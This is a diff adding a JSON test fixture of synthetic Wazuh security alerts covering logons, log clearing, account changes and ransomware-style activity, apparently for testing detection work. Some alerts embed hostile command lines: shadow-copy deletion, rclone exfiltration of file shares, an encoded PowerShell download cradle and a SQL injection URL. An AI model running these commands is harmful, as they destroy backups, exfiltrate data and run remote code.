@@ -1,0 +1,707 @@
+{
+  "_comment": "Synthetic Wazuh 4.14 alerts in the JSON shape integratord passes to integrations. Rule ids, levels, groups and MITRE ids follow the 4.14.9 ruleset; addresses are RFC 5737 documentation ranges; names are invented.",
+  "win_logon_failed": {
+    "timestamp": "2026-03-01T12:00:00.000+0000",
+    "rule": {
+      "level": 5,
+      "description": "Logon Failure - Unknown user or bad password",
+      "id": "60122",
+      "mitre": {
+        "id": [
+          "T1531"
+        ],
+        "tactic": [
+          "Impact"
+        ],
+        "technique": [
+          "Account Access Removal"
+        ]
+      },
+      "groups": [
+        "windows",
+        "windows_security",
+        "authentication_failed"
+      ]
+    },
+    "agent": {
+      "id": "003",
+      "name": "pc-03",
+      "ip": "192.0.2.33"
+    },
+    "manager": {
+      "name": "wazuh"
+    },
+    "id": "1772366400.1001",
+    "decoder": {
+      "name": "windows_eventchannel"
+    },
+    "data": {
+      "win": {
+        "system": {
+          "eventID": "4625",
+          "computer": "pc-03.example.test"
+        },
+        "eventdata": {
+          "ipAddress": "198.51.100.20",
+          "targetUserName": "mario.rossi",
+          "logonType": "10",
+          "targetUserSid": "S-1-0-0"
+        }
+      }
+    },
+    "location": "EventChannel"
+  },
+  "win_logon_success": {
+    "timestamp": "2026-03-01T12:05:00.000+0000",
+    "rule": {
+      "level": 3,
+      "description": "Windows Logon Success",
+      "id": "60106",
+      "mitre": {
+        "id": [
+          "T1078"
+        ],
+        "tactic": [
+          "Defense Evasion",
+          "Persistence",
+          "Privilege Escalation",
+          "Initial Access"
+        ],
+        "technique": [
+          "Valid Accounts"
+        ]
+      },
+      "groups": [
+        "windows",
+        "windows_security",
+        "authentication_success"
+      ]
+    },
+    "agent": {
+      "id": "003",
+      "name": "pc-03",
+      "ip": "192.0.2.33"
+    },
+    "id": "1772366700.1002",
+    "decoder": {
+      "name": "windows_eventchannel"
+    },
+    "data": {
+      "win": {
+        "system": {
+          "eventID": "4624"
+        },
+        "eventdata": {
+          "ipAddress": "198.51.100.20",
+          "targetUserName": "mario.rossi",
+          "logonType": "10",
+          "targetUserSid": "S-1-5-21-1111111111-2222222222-3333333333-1104"
+        }
+      }
+    }
+  },
+  "win_logon_local": {
+    "timestamp": "2026-03-01T12:06:00.000+0000",
+    "rule": {
+      "level": 3,
+      "description": "Windows Logon Success",
+      "id": "60106",
+      "groups": [
+        "windows",
+        "authentication_success"
+      ]
+    },
+    "agent": {
+      "id": "003",
+      "name": "pc-03",
+      "ip": "192.0.2.33"
+    },
+    "id": "1772366760.1003",
+    "data": {
+      "win": {
+        "system": {
+          "eventID": "4624"
+        },
+        "eventdata": {
+          "ipAddress": "-",
+          "targetUserName": "mario.rossi"
+        }
+      }
+    }
+  },
+  "sshd_failed": {
+    "timestamp": "2026-03-01T12:10:00.000+0000",
+    "rule": {
+      "level": 5,
+      "description": "sshd: authentication failed.",
+      "id": "5760",
+      "mitre": {
+        "id": [
+          "T1110.001",
+          "T1021.004"
+        ],
+        "tactic": [
+          "Credential Access",
+          "Lateral Movement"
+        ]
+      },
+      "groups": [
+        "syslog",
+        "sshd",
+        "authentication_failed"
+      ]
+    },
+    "agent": {
+      "id": "005",
+      "name": "nas",
+      "ip": "192.0.2.50"
+    },
+    "id": "1772367000.1004",
+    "decoder": {
+      "name": "sshd"
+    },
+    "data": {
+      "srcip": "203.0.113.7",
+      "srcport": "50122",
+      "dstuser": "backup"
+    },
+    "full_log": "Mar  1 12:10:00 nas sshd[999]: Failed password for backup from 203.0.113.7 port 50122 ssh2"
+  },
+  "log_cleared": {
+    "timestamp": "2026-03-01T12:20:00.000+0000",
+    "rule": {
+      "level": 9,
+      "description": "Windows audit log was cleared",
+      "id": "60117",
+      "mitre": {
+        "id": [
+          "T1070.004"
+        ],
+        "tactic": [
+          "Defense Evasion"
+        ]
+      },
+      "groups": [
+        "windows",
+        "logs_cleared"
+      ]
+    },
+    "agent": {
+      "id": "003",
+      "name": "pc-03",
+      "ip": "192.0.2.33"
+    },
+    "id": "1772367600.1005",
+    "data": {
+      "win": {
+        "system": {
+          "eventID": "1102"
+        },
+        "eventdata": {
+          "subjectUserName": "mario.rossi"
+        }
+      }
+    }
+  },
+  "defender_rtp_disabled": {
+    "timestamp": "2026-03-01T12:21:00.000+0000",
+    "rule": {
+      "level": 5,
+      "description": "Windows Defender: Antivirus real-time protection is disabled",
+      "id": "62152",
+      "groups": [
+        "windows",
+        "windows_defender"
+      ]
+    },
+    "agent": {
+      "id": "003",
+      "name": "pc-03",
+      "ip": "192.0.2.33"
+    },
+    "id": "1772367660.1006",
+    "data": {
+      "win": {
+        "system": {
+          "eventID": "5001"
+        }
+      }
+    }
+  },
+  "agent_disconnected": {
+    "timestamp": "2026-03-01T12:30:00.000+0000",
+    "rule": {
+      "level": 3,
+      "description": "Wazuh agent disconnected.",
+      "id": "504",
+      "mitre": {
+        "id": [
+          "T1562.001"
+        ],
+        "tactic": [
+          "Defense Evasion"
+        ]
+      },
+      "groups": [
+        "wazuh",
+        "agent_flooding"
+      ]
+    },
+    "agent": {
+      "id": "000",
+      "name": "wazuh-manager"
+    },
+    "id": "1772368200.1007",
+    "full_log": "Agent disconnected: 'pc-07-192.0.2.40'."
+  },
+  "admin_group_changed": {
+    "timestamp": "2026-03-01T12:40:00.000+0000",
+    "rule": {
+      "level": 12,
+      "description": "Administrators Group Changed",
+      "id": "60154",
+      "mitre": {
+        "id": [
+          "T1484"
+        ],
+        "tactic": [
+          "Defense Evasion",
+          "Privilege Escalation"
+        ]
+      },
+      "groups": [
+        "windows",
+        "group_changed",
+        "win_group_changed"
+      ]
+    },
+    "agent": {
+      "id": "010",
+      "name": "srv-01",
+      "ip": "192.0.2.10"
+    },
+    "id": "1772368800.1008",
+    "data": {
+      "win": {
+        "system": {
+          "eventID": "4732"
+        },
+        "eventdata": {
+          "targetSid": "S-1-5-32-544",
+          "targetUserName": "Administrators",
+          "memberName": "CN=Svc Helper,OU=Service,DC=example,DC=test",
+          "subjectUserName": "mario.rossi",
+          "memberSid": "S-1-5-21-1111111111-2222222222-3333333333-1109"
+        }
+      }
+    }
+  },
+  "user_created": {
+    "timestamp": "2026-03-01T12:41:00.000+0000",
+    "rule": {
+      "level": 8,
+      "description": "User account enabled or created",
+      "id": "60109",
+      "mitre": {
+        "id": [
+          "T1098"
+        ],
+        "tactic": [
+          "Persistence",
+          "Privilege Escalation"
+        ]
+      },
+      "groups": [
+        "windows",
+        "adduser",
+        "account_changed"
+      ]
+    },
+    "agent": {
+      "id": "010",
+      "name": "srv-01",
+      "ip": "192.0.2.10"
+    },
+    "id": "1772368860.1009",
+    "data": {
+      "win": {
+        "system": {
+          "eventID": "4720"
+        },
+        "eventdata": {
+          "targetUserName": "svc-helper",
+          "subjectUserName": "mario.rossi",
+          "targetSid": "S-1-5-21-1111111111-2222222222-3333333333-1109"
+        }
+      }
+    }
+  },
+  "service_created": {
+    "timestamp": "2026-03-01T12:42:00.000+0000",
+    "rule": {
+      "level": 5,
+      "description": "New Windows Service Created",
+      "id": "61138",
+      "mitre": {
+        "id": [
+          "T1543.003"
+        ],
+        "tactic": [
+          "Persistence",
+          "Privilege Escalation"
+        ]
+      },
+      "groups": [
+        "windows",
+        "windows_system"
+      ]
+    },
+    "agent": {
+      "id": "010",
+      "name": "srv-01",
+      "ip": "192.0.2.10"
+    },
+    "id": "1772368920.1010",
+    "data": {
+      "win": {
+        "system": {
+          "eventID": "7045"
+        },
+        "eventdata": {
+          "serviceName": "Remote Helper",
+          "imagePath": "C:\\Program Files\\Helper\\helper.exe"
+        }
+      }
+    }
+  },
+  "no_mitre_service": {
+    "timestamp": "2026-03-01T12:43:00.000+0000",
+    "rule": {
+      "level": 7,
+      "description": "A service was installed",
+      "id": "99999",
+      "groups": [
+        "windows"
+      ]
+    },
+    "agent": {
+      "id": "010",
+      "name": "srv-01",
+      "ip": "192.0.2.10"
+    },
+    "id": "1772368980.1011",
+    "data": {
+      "win": {
+        "system": {
+          "eventID": "7045"
+        }
+      }
+    }
+  },
+  "web_attack": {
+    "timestamp": "2026-03-01T13:00:00.000+0000",
+    "rule": {
+      "level": 7,
+      "description": "SQL injection attempt.",
+      "id": "31103",
+      "mitre": {
+        "id": [
+          "T1190"
+        ],
+        "tactic": [
+          "Initial Access"
+        ]
+      },
+      "groups": [
+        "web",
+        "accesslog",
+        "attack",
+        "sql_injection"
+      ]
+    },
+    "agent": {
+      "id": "011",
+      "name": "web-01",
+      "ip": "192.0.2.80"
+    },
+    "id": "1772370000.1012",
+    "decoder": {
+      "name": "web-accesslog"
+    },
+    "data": {
+      "srcip": "203.0.113.9",
+      "url": "/index.php?id=1' OR '1'='1"
+    }
+  },
+  "malware": {
+    "timestamp": "2026-03-01T13:10:00.000+0000",
+    "rule": {
+      "level": 12,
+      "description": "VirusTotal: Alert - 12 engines detected this file",
+      "id": "87105",
+      "groups": [
+        "virustotal"
+      ]
+    },
+    "agent": {
+      "id": "003",
+      "name": "pc-03",
+      "ip": "192.0.2.33"
+    },
+    "id": "1772370600.1013"
+  },
+  "fim_changed": {
+    "timestamp": "2026-03-01T13:20:00.000+0000",
+    "rule": {
+      "level": 7,
+      "description": "Integrity checksum changed.",
+      "id": "550",
+      "groups": [
+        "ossec",
+        "syscheck",
+        "syscheck_entry_modified",
+        "syscheck_file"
+      ]
+    },
+    "agent": {
+      "id": "010",
+      "name": "srv-01",
+      "ip": "192.0.2.10"
+    },
+    "id": "1772371200.1014",
+    "syscheck": {
+      "path": "C:\\Windows\\System32\\drivers\\etc\\hosts",
+      "event": "modified"
+    }
+  },
+  "agent_any_ip": {
+    "timestamp": "2026-03-01T13:30:00.000+0000",
+    "rule": {
+      "level": 7,
+      "description": "Something on a host without a fixed address",
+      "id": "5402",
+      "groups": [
+        "syslog"
+      ]
+    },
+    "agent": {
+      "id": "012",
+      "name": "laptop-09",
+      "ip": "any"
+    },
+    "id": "1772371800.1015"
+  },
+  "helper_logon_remote": {
+    "timestamp": "2026-03-01T14:00:00.000+0000",
+    "rule": {
+      "level": 3,
+      "description": "Windows Logon Success",
+      "id": "60106",
+      "mitre": {
+        "id": [
+          "T1078"
+        ],
+        "tactic": [
+          "Defense Evasion",
+          "Persistence",
+          "Privilege Escalation",
+          "Initial Access"
+        ]
+      },
+      "groups": [
+        "windows",
+        "windows_security",
+        "authentication_success"
+      ]
+    },
+    "agent": {
+      "id": "010",
+      "name": "srv-01",
+      "ip": "192.0.2.10"
+    },
+    "id": "1772373600.1016",
+    "data": {
+      "win": {
+        "system": {
+          "eventID": "4624"
+        },
+        "eventdata": {
+          "ipAddress": "203.0.113.44",
+          "targetUserName": "svc-helper",
+          "targetUserSid": "S-1-5-21-1111111111-2222222222-3333333333-1109",
+          "logonType": "10"
+        }
+      }
+    }
+  },
+  "recovery_inhibited": {
+    "timestamp": "2026-03-01T15:00:00.000+0000",
+    "rule": {
+      "level": 12,
+      "description": "seetact: shadow copies deleted or shrunk with vssadmin",
+      "id": "100710",
+      "mitre": {
+        "id": [
+          "T1490"
+        ],
+        "tactic": [
+          "Impact"
+        ],
+        "technique": [
+          "Inhibit System Recovery"
+        ]
+      },
+      "groups": [
+        "teufelsberg",
+        "recovery_inhibited",
+        "sysmon_event1"
+      ]
+    },
+    "agent": {
+      "id": "010",
+      "name": "srv-01",
+      "ip": "192.0.2.10"
+    },
+    "id": "1772377200.1017",
+    "data": {
+      "win": {
+        "system": {
+          "eventID": "1"
+        },
+        "eventdata": {
+          "commandLine": "vssadmin.exe delete shadows /all /quiet",
+          "image": "C:\\Windows\\System32\\vssadmin.exe"
+        }
+      }
+    }
+  },
+  "transfer_tool_sysmon": {
+    "timestamp": "2026-03-01T16:00:00.000+0000",
+    "rule": {
+      "level": 5,
+      "description": "seetact: a renamed data-transfer tool was started",
+      "id": "100731",
+      "mitre": {
+        "id": [
+          "T1567.002",
+          "T1048"
+        ],
+        "tactic": [
+          "Exfiltration"
+        ],
+        "technique": [
+          "Exfiltration to Cloud Storage",
+          "Exfiltration Over Alternative Protocol"
+        ]
+      },
+      "groups": [
+        "teufelsberg",
+        "transfer_tool",
+        "sysmon_event1"
+      ]
+    },
+    "agent": {
+      "id": "010",
+      "name": "srv-01",
+      "ip": "192.0.2.10"
+    },
+    "id": "1772380800.2001",
+    "data": {
+      "win": {
+        "system": {
+          "eventID": "1"
+        },
+        "eventdata": {
+          "image": "C:\\ProgramData\\svchelper.exe",
+          "originalFileName": "rclone.exe",
+          "commandLine": "svchelper.exe copy \\\\fs01\\shares remote:data"
+        }
+      }
+    }
+  },
+  "transfer_tool_4688": {
+    "timestamp": "2026-03-01T16:05:00.000+0000",
+    "rule": {
+      "level": 5,
+      "description": "seetact: a data-transfer tool was started",
+      "id": "100732",
+      "mitre": {
+        "id": [
+          "T1567.002",
+          "T1048"
+        ],
+        "tactic": [
+          "Exfiltration"
+        ],
+        "technique": [
+          "Exfiltration to Cloud Storage",
+          "Exfiltration Over Alternative Protocol"
+        ]
+      },
+      "groups": [
+        "teufelsberg",
+        "transfer_tool",
+        "windows",
+        "windows_security"
+      ]
+    },
+    "agent": {
+      "id": "011",
+      "name": "fs-01",
+      "ip": "192.0.2.12"
+    },
+    "id": "1772381100.2002",
+    "data": {
+      "win": {
+        "system": {
+          "eventID": "4688"
+        },
+        "eventdata": {
+          "newProcessName": "C:\\Users\\Public\\WinSCP\\WinSCP.com",
+          "commandLine": "WinSCP.com /script=upload.txt"
+        }
+      }
+    }
+  },
+  "encoded_powershell": {
+    "timestamp": "2026-03-01T17:00:00.000+0000",
+    "rule": {
+      "level": 10,
+      "description": "seetact: PowerShell started with an encoded command",
+      "id": "100740",
+      "mitre": {
+        "id": [
+          "T1059.001"
+        ],
+        "tactic": [
+          "Execution"
+        ],
+        "technique": [
+          "PowerShell"
+        ]
+      },
+      "groups": [
+        "teufelsberg",
+        "execution_encoded",
+        "sysmon_event1"
+      ]
+    },
+    "agent": {
+      "id": "010",
+      "name": "srv-01",
+      "ip": "192.0.2.10"
+    },
+    "id": "1772384400.3001",
+    "data": {
+      "win": {
+        "system": {
+          "eventID": "1"
+        },
+        "eventdata": {
+          "image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+          "commandLine": "powershell.exe -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkA"
+        }
+      }
+    }
+  }
+}
